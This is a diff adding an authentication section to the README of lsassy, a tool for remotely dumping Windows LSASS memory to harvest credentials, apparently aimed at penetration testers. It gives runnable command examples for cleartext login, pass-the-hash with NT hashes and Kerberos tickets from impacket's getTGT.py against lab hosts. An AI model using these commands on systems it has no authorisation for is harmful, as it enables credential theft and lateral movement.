@@ -101,6 +101,59 @@ lsassy -d adsec.local -u pixis -p h4cknd0 dc01.adsec.local -m 4
 lsassy -d adsec.local -u pixis -p h4cknd0 dc01.adsec.local -m 5 --dumpert /opt/Sysinternals/dumpert.exe
 ```
 
+## Authentication methods
+
+There are three different ways to authenticate against remote targets using **lsassy**. The only requirement is that the user needs to have local administration rights on the remote targets.
+
+### Cleartext credentials
+
+First and most obvious one is by using clear text credentials. It can either be a local or domain user.
+
+```bash
+# Local user
+lsassy -u pixis -p p4ssw0rd server01.adsec.local
+
+# Domain user
+lsassy -d adsec.local -u jsnow -p WinterIsComing server01.adsec.local
+```
+
+### Pass-the-hash
+
+It is also possible to authenticate using user's NT hash. You can either provide LM:NT or only NT version.
+
+```bash
+lsassy -d adsec.local -u jsnow -H 38046f6aa4f7283f9a6b7e1575452109 server01.adsec.local
+aad3b435b51404eeaad3b435b51404ee
+
+# Or
+
+lsassy -d adsec.local -u jsnow -H aad3b435b51404eeaad3b435b51404ee:38046f6aa4f7283f9a6b7e1575452109 server01.adsec.local
+```
+
+### Kerberos
+
+You can also authenticate using Kerberos. For this to work, you will need to have a valid ticket saved on disk, and ticket's path needs to be provided in `KRB5CCNAME` environment variable. For testing purpose, this can be achieved using impacket **getTGT.py** tool.
+
+```bash
+getTGT.py adsec.local/jsnow:WinterIsComing -dc-ip dc01.adsec.local
+```
+
+This command will request a TGT and save it in `jsnow.ccache` file.
+
+In order for **lsassy** to know which ticket to use, you'll need to explicitly set the ticket's path in `KRB5CCNAME` environment variable.
+
+```bash
+export KRB5CCNAME="/home/pixis/jsnow.ccache"
+```
+
+When it's correctly configured, you should be able to use that ticket for authentication using `-k` parameter. Since you're using this ticket, you don't need to provide other authentication information anymore.
+
+```bash
+lsassy -k server01.adsec.local
+```
+
+Note that for this to work, you will need a valid DNS configuration, either dynamic with a valid DNS server, or static using `hosts` file. Moreover, you should always use FQDN when generating tickets and using **lsassy**, i.e. use `server01.adsec.local` instead of `server01`.
+
 ## Output
 
 ### Screen format
